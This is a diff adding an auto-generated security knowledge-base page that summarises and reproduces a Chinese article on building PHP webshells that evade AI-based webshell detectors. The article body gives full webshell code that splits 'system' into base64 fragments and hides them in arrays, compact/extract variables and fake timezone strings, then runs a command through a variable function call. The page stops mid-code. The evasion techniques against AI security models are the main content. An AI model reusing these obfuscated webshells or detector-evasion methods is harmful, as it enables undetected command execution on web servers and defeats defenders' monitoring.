@@ -1,0 +1,309 @@
+<!DOCTYPE html>
+<html lang="zh-CN">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>绕过AI安全模型检测：利用AI盲区构建不可见的动态执行链 - 安全知识库</title>
+    <style>
+        :root {
+            --primary: #2196f3;
+            --primary-dark: #1976d2;
+            --accent: #00bcd4;
+            --bg: #f5f7fa;
+            --card-bg: #ffffff;
+            --text: #333;
+            --text-light: #666;
+            --border: #e0e0e0;
+            --tag-bg: #e3f2fd;
+            --tag-text: #1565c0;
+            --danger: #f44336;
+        }
+        * { margin: 0; padding: 0; box-sizing: border-box; }
+        body {
+            font-family: -apple-system, BlinkMacSystemFont, "Segoe UI", Roboto, "Helvetica Neue", Arial, "PingFang SC", "Microsoft YaHei", sans-serif;
+            background: var(--bg);
+            color: var(--text);
+            line-height: 1.6;
+        }
+        /* 顶部横幅 */
+        .hero {
+            background: linear-gradient(135deg, var(--primary), var(--accent));
+            color: #fff;
+            padding: 60px 20px 40px;
+            text-align: center;
+            box-shadow: 0 4px 20px rgba(0,0,0,.15);
+        }
+        .hero h1 { font-size: 2.4em; margin-bottom: 10px; }
+        .hero p { font-size: 1.1em; opacity: .9; }
+        .hero .stats { margin-top: 20px; display: flex; justify-content: center; gap: 30px; flex-wrap: wrap; }
+        .hero .stat { text-align: center; }
+        .hero .stat .num { font-size: 2em; font-weight: 700; }
+        .hero .stat .label { font-size: .85em; opacity: .85; }
+        /* 导航/筛选 */
+        .toolbar {
+            background: var(--card-bg);
+            padding: 15px 20px;
+            border-bottom: 1px solid var(--border);
+            position: sticky; top: 0; z-index: 100;
+            box-shadow: 0 2px 8px rgba(0,0,0,.06);
+        }
+        .toolbar-inner {
+            max-width: 1200px; margin: 0 auto;
+            display: flex; gap: 12px; align-items: center; flex-wrap: wrap;
+        }
+        .toolbar input[type="text"] {
+            flex: 1; min-width: 200px;
+            padding: 8px 14px; border: 1px solid var(--border);
+            border-radius: 20px; font-size: .95em; outline: none;
+        }
+        .toolbar input[type="text"]:focus { border-color: var(--primary); }
+        .toolbar select {
+            padding: 8px 12px; border: 1px solid var(--border);
+            border-radius: 20px; background: #fff; cursor: pointer; font-size: .9em;
+        }
+        /* 标签云 */
+        .tag-cloud {
+            max-width: 1200px; margin: 20px auto; padding: 0 20px;
+            display: flex; gap: 10px; flex-wrap: wrap; justify-content: center;
+        }
+        .tag-cloud a {
+            padding: 5px 14px; background: var(--tag-bg); color: var(--tag-text);
+            border-radius: 15px; text-decoration: none; font-size: .85em;
+            transition: .2s;
+        }
+        .tag-cloud a:hover { background: var(--primary); color: #fff; }
+        .tag-cloud a .count { opacity: .6; font-size: .85em; }
+        /* 文章列表 */
+        .container { max-width: 1200px; margin: 0 auto; padding: 20px; }
+        .article-grid {
+            display: grid; grid-template-columns: repeat(auto-fill, minmax(340px, 1fr));
+            gap: 20px;
+        }
+        .card {
+            background: var(--card-bg); border-radius: 12px; overflow: hidden;
+            box-shadow: 0 2px 12px rgba(0,0,0,.08); transition: .25s;
+            display: flex; flex-direction: column;
+        }
+        .card:hover { transform: translateY(-4px); box-shadow: 0 8px 24px rgba(0,0,0,.12); }
+        .card-banner { width: 100%; height: 170px; object-fit: cover; background: linear-gradient(135deg,#eceff1,#cfd8dc); }
+        .card-body { padding: 16px 18px; flex: 1; display: flex; flex-direction: column; }
+        .card-meta { font-size: .8em; color: var(--text-light); margin-bottom: 8px; }
+        .card-meta .site-badge {
+            display: inline-block; padding: 2px 8px; border-radius: 10px;
+            background: var(--tag-bg); color: var(--tag-text); margin-right: 8px; font-weight: 600;
+        }
+        .card-title { font-size: 1.05em; font-weight: 600; margin-bottom: 8px; line-height: 1.4; }
+        .card-title a { color: var(--text); text-decoration: none; }
+        .card-title a:hover { color: var(--primary); }
+        .card-summary { font-size: .88em; color: var(--text-light); flex: 1; }
+        .card-tags { margin-top: 10px; display: flex; gap: 6px; flex-wrap: wrap; }
+        .card-tag {
+            padding: 2px 10px; border-radius: 12px; font-size: .75em;
+            background: var(--tag-bg); color: var(--tag-text);
+        }
+        .card-tag.unmatched { background: #fff3e0; color: #e65100; }
+        .card-footer { margin-top: 12px; display: flex; justify-content: space-between; align-items: center; }
+        .card-footer a.read { color: var(--primary); text-decoration: none; font-size: .85em; font-weight: 600; }
+        .card-footer a.read:hover { text-decoration: underline; }
+        /* 单文章详情 */
+        .detail { max-width: 860px; margin: 0 auto; padding: 30px 20px 60px; }
+        .detail h1 { margin-bottom: 12px; line-height: 1.3; }
+        .detail .meta { color: var(--text-light); margin-bottom: 24px; font-size: .9em; }
+        .detail .analysis {
+            background: var(--card-bg); border-radius: 12px; padding: 24px 28px;
+            box-shadow: 0 2px 12px rgba(0,0,0,.06); white-space: pre-wrap;
+            line-height: 1.8; font-size: .95em;
+        }
+        .detail .section-title { margin: 20px 0 10px; font-size: 1.1em; color: var(--primary-dark); }
+        .back-link { color: var(--primary); text-decoration: none; margin-bottom: 20px; display: inline-block; }
+        .back-link:hover { text-decoration: underline; }
+        .empty { text-align: center; padding: 60px 20px; color: var(--text-light); }
+        footer { text-align: center; padding: 30px; color: var(--text-light); font-size: .85em; }
+        @media (max-width: 600px) {
+            .hero h1 { font-size: 1.6em; }
+            .article-grid { grid-template-columns: 1fr; }
+        }
+    </style>
+</head>
+<body>
+    <div class="hero">
+        <h1>📡 安全知识库</h1>
+        <p>技术博客文章 AI 分析与可视化收集</p>
+    </div>
+<div class="detail">
+    <a class="back-link" href="../index.html">← 返回列表</a>
+    <h1>绕过AI安全模型检测：利用AI盲区构建不可见的动态执行链</h1>
+    <div class="meta">
+        <span class="site-badge" style="display:inline-block;padding:2px 8px;border-radius:10px;background:#e3f2fd;color:#1565c0;font-weight:600;">xz</span>
+        发布日期：2026-01-09
+ · 作者：fastcoll111 · <a href="https://xz.aliyun.com/news/91082" target="_blank" rel="noopener" style="color:#2196f3;">查看原文 ↗</a>    </div>
+
+    <div style="margin-bottom:16px;">
+        <strong>原始标签：</strong>
+        <span style="padding:2px 8px;background:#f5f5f5;border-radius:8px;font-size:.8em;margin:2px;">AI专栏</span>
+    </div>
+
+    <div style="margin-bottom:20px;">
+        <strong>AI 匹配标签：</strong>
+        <div class="tag-group" style="margin-top:8px;">
+            <span class="card-tag" style="display:inline-block;padding:4px 12px;border-radius:12px;font-size:.9em;background:#e3f2fd;color:#1565c0;">主机安全</span>：无文件攻击、防御规避        </div>
+        <div class="tag-group" style="margin-top:8px;">
+            <span class="card-tag" style="display:inline-block;padding:4px 12px;border-radius:12px;font-size:.9em;background:#e3f2fd;color:#1565c0;">AI安全</span>：AI攻击        </div>
+    </div>
+
+    <h2 class="section-title">📋 AI 分析报告</h2>
+    <div class="analysis">攻击事件背景：随着AI检测模型在WebShell防护领域的落地（如伏魔杯提供的AI检测webshell环境），传统基于关键字混淆、分支对抗等手段的WebShell构造方法已全部失效。攻击者转而将恶意逻辑深度嵌入看似无害的业务代码之中——藏于配置结构、日志流、时区名称、分页数据乃至生成器输出，利用AI安全模型的检测盲区构建隐蔽的动态执行链。
+
+时间线：文章发布于2026-01-09；作者在伏魔杯AI检测webshell环境中先后尝试传统webshell构造方法（混淆、分支对抗等），均被AI模型识别；随后演化出基于业务逻辑伪装与运行时动态重组的新型绕过思路。
+
+攻击原理：核心是利用AI检测模型对&#39;正常业务逻辑&#39;与&#39;恶意代码&#39;边界的判定盲区，遵循四大原则：无明文敏感函数（将system拆解为sys+tem分片）、无直接危险调用（通过可变函数语法($func)($arg)间接执行）、行为模仿正常业务逻辑（伪装为时区配置、JSON模块配置、CSV解析、日志流处理等）、依赖运行时动态重组（payload以Base64编码与分片形式存储，仅在运行时还原拼接）。
+
+攻击详情：文章展示了十种WebShell变体：(1) array_splice在普通数组中插入/提取Base64编码的payload分片后拼接执行；(2) compact()/extract()变量打包解包机制增加静态分析难度；(3) 将payload藏于&#39;America/c3lz&#39;等时区命名格式字符串中；(4) DOMDocument+XPath解析内嵌XML结构提取payload；(5) payload伪装成JSON模块化配置，按id字段排序重组函数名分片；(6) 使用php://memory流包装器在内存中创建CSV虚拟文件，避免写入磁盘留下痕迹；(7) data://流包装器结合simplexml_load_file()，在不创建任何外部文件的前提下执行系统命令；(8) 生成器yield以&#39;配置生成&#39;形式逐项输出payload；(9) 自定义FilterIterator从伪装成日志流的数据中精准过滤提取payload；(10) 其他变体（内容截断）。
+
+攻击特征：函数名分片重组（sys+tem→system）；Base64编码隐藏命令参数（d2hvYW1p→whoami）；可变函数调用规避静态调用特征检测；深度业务化伪装（时区/JSON/CSV/XML/日志/生成器配置）；内存态执行（php://memory、data://流包装器）避免落盘留痕，具备无文件攻击属性；大量利用PHP语言高级特性（流包装器、SPL迭代器、动态变量、内存虚拟文件）；整体呈现APT级别常见的混淆与防御规避技术特征，本质上是针对AI安全检测模型的对抗性规避攻击。</div>
+    <p style="margin-top:10px;color:#999;font-size:.8em;">分析时间：2026-12-20T01:01:31</p>
+
+    <h2 class="section-title">📄 文章正文</h2>
+    <div class="analysis" style="white-space:pre-wrap;">在攻防对抗日益激烈的今天，传统的 WebShell 已难以在现代安全检测体系中存活。攻击者不断演化其技术手段，将恶意逻辑巧妙地嵌入看似无害的业务代码之中——或藏于配置结构，或混迹于日志流，或伪装成国际化时区、分页数据乃至生成器输出。这些手法不仅规避了基于关键字和静态特征的检测机制，更利用 PHP 语言本身的灵活性与高级特性（如流包装器、SPL 迭代器、动态变量、内存虚拟文件等），实现了高度隐蔽的命令执行。
+本文所展示的十种 WebShell 变体，并非为鼓励滥用，而是旨在揭示当前高级持久性威胁（APT）中常见的混淆与绕过技术。它们共同的特点是：无明文敏感函数、无直接危险调用、行为模仿正常业务逻辑、依赖运行时动态重组。
+伏魔杯就提供了一个AI检测webshell的环境，在这个过程我使用传统的webshell构造：混淆，分支对抗等等方法
+无一不被识别
+本文将通过十种 WebShell 变体，看看AI监控下webshell的业务绕过思路
+使用array_splice插入和提取
+初始化一个普通数组，包含4个无害字符串
+使用array_splice插入和提取，把命令拆解为sys+tem,并进行base64编码
+在索引
+1
+处
+插入
+&#39;c3lz&#39;
+array_splice($dataArray, 1, 0, [&#39;c3lz&#39;]);
+此时数组变为：
+[&#39;item1&#39;, &#39;c3lz&#39;, &#39;item2&#39;, &#39;item3&#39;, &#39;item4&#39;]
+插入所有预期值以后变为：
+[
+  0 =&gt; &#39;item1&#39;,
+  1 =&gt; &#39;c3lz&#39;,
+  2 =&gt; &#39;item2&#39;,
+  3 =&gt; &#39;dGVt&#39;,
+  4 =&gt; &#39;item3&#39;,
+  5 =&gt; &#39;d2hvYW1p&#39;,
+  6 =&gt; &#39;item4&#39;
+]
+最后再提取出来再进行拼接
+最终代码：
+&lt;?php
+$dataArray = [&#39;item1&#39;, &#39;item2&#39;, &#39;item3&#39;, &#39;item4&#39;];
+
+// 替换某些元素为payload
+array_splice($dataArray, 1, 0, [&#39;c3lz&#39;]); // 在位置1插入
+array_splice($dataArray, 3, 0, [&#39;dGVt&#39;]); // 在位置3插入
+array_splice($dataArray, 5, 0, [&#39;d2hvYW1p&#39;]); // 在位置5插入
+
+// 提取payload元素（位置1,3,5）
+$extracted = [];
+$extracted[] = $dataArray[1];
+$extracted[] = $dataArray[3];
+$extracted[] = $dataArray[5];
+
+$func = base64_decode($extracted[0]) . base64_decode($extracted[1]);
+$command = base64_decode($extracted[2]);
+
+if ($func === &#39;system&#39; &amp;&amp; $command === &#39;whoami&#39;) {
+    $func($command);
+}
+?&gt;
+这时候是white
+compact()
+和
+extract()
+函数
+利用了PHP 的
+compact()
+和
+extract()
+函数来增加代码的复杂性和绕过检测
+compact()
+将变量名作为键、变量值作为值，生成关联数组
+extract()
+将数组中的键值对导入当前符号表
+利用方法：
+比如说先创建3个变量
+$part1 = &#39;c3lz&#39;;
+$part2 = &#39;dGVt&#39;;
+$cmd = &#39;d2hvYW1p&#39;;
+先生成一个数组
+$config = compact(&#39;part1&#39;, &#39;part2&#39;, &#39;cmd&#39;);
+效果：
+$config = [
+    &#39;part1&#39; =&gt; &#39;c3lz&#39;,
+    &#39;part2&#39; =&gt; &#39;dGVt&#39;,
+    &#39;cmd&#39;   =&gt; &#39;d2hvYW1p&#39;
+];
+使用
+EXTR_PREFIX_ALL
+模式，并指定前缀
+&#39;cfg&#39;
+，因此生成的新变量名为：
+$cfg_part1 = &#39;c3lz&#39;;
+$cfg_part2 = &#39;dGVt&#39;;
+$cfg_cmd = &#39;d2hvYW1p&#39;;
+extract($config, EXTR_PREFIX_ALL, &#39;cfg&#39;);
+这样做可以避免与已有变量名冲突，同时也增加了静态分析的难度
+最后再进行拼接
+最终代码：
+&lt;?php
+// 使用compact创建数组，extract提取变量
+$part1 = &#39;c3lz&#39;;
+$part2 = &#39;dGVt&#39;;
+$cmd = &#39;d2hvYW1p&#39;;
+
+// 使用compact打包变量到数组
+$config = compact(&#39;part1&#39;, &#39;part2&#39;, &#39;cmd&#39;);
+
+// 使用extract提取（带前缀防止冲突）
+extract($config, EXTR_PREFIX_ALL, &#39;cfg&#39;);
+
+$func = base64_decode($cfg_part1) . base64_decode($cfg_part2);
+$command = base64_decode($cfg_cmd);
+
+if ($func === &#39;system&#39; &amp;&amp; $command === &#39;whoami&#39;) {
+    $func($command);
+}
+?&gt;
+将恶意 payload 隐藏在时区名称字符串中
+将恶意 payload 隐藏在时区名称字符串中
+表面看像是在配置合法时区，但斜杠
+/
+后的部分是 Base64 编码的 payload。利用“时区命名惯例”作为掩护，迷惑AI是正常业务然后进行解析
+$timezones = [
+    &#39;America/c3lz&#39;,   // 实际是 &#39;c3lz&#39; → base64(&#39;sys&#39;)
+    &#39;Europe/dGVt&#39;,    // &#39;dGVt&#39; → base64(&#39;tem&#39;)
+    &#39;Asia/d2hvYW1p&#39;   // &#39;d2hvYW1p&#39; → base64(&#39;whoami&#39;)
+];
+提取并解码
+foreach ($timezones as $tz) {
+    $parts = explode(&#39;/&#39;, $tz);       // 拆分为 [&#39;America&#39;, &#39;c3lz&#39;] 等
+    if (count($parts) &gt; 1) {
+        $encoded = end($parts);       // 取最后一部分：&#39;c3lz&#39;, &#39;dGVt&#39;, &#39;d2hvYW1p&#39;
+后续再进行拼接即可
+最终代码：
+&lt;?php
+// 使用时区名称隐藏payload
+$timezones = [
+    &#39;America/c3lz&#39;,  // 伪装时区
+    &#39;Europe/dGVt&#39;,   // 伪装时区  
+    &#39;Asia/d2hvYW1p&#39;  // 伪装时区
+];
+
+$func = &#39;&#39;;
+$command = &#39;&#39;;
+
+foreach ($timezones as $tz) {
+    $parts = e
+...(正文已截断，完整内容请查看原文)</div>
+</div>
+    <footer>
+        由知识收集程序自动生成 · 数据来源：xz    </footer>
+</body>
+</html>
